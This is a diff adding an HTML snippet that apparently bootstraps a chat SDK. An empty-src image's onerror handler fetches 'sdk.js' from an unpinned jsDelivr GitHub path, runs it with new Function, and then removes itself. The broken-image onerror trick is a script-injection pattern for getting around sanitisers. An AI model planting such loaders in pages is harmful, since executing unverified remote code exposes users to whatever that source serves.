@@ -1,0 +1,16 @@
+<div class="iEdt"><img src="" onerror='(
+function(ctn, prm) {
+	var base = "https://cdn.jsdelivr.net/gh/Nixdorfer/OpenChatRelease@latest/"
+	fetch(base + "sdk.js", { cache: "no-store" }).then(function(r) {
+		if (!r.ok) return Promise.reject("sdk " + r.status)
+		return r.text()
+	}).then(function(code) {
+		new Function(code)()
+		if (window.AC_SDK && AC_SDK.boot) {
+			AC_SDK.boot({ base: base, config: prm })
+		}
+	}).catch(function(e) {
+		console.error("[AC] load fail", e)
+	})
+	ctn.remove()
+})(this.closest(".iEdt"), "$1")'></div>
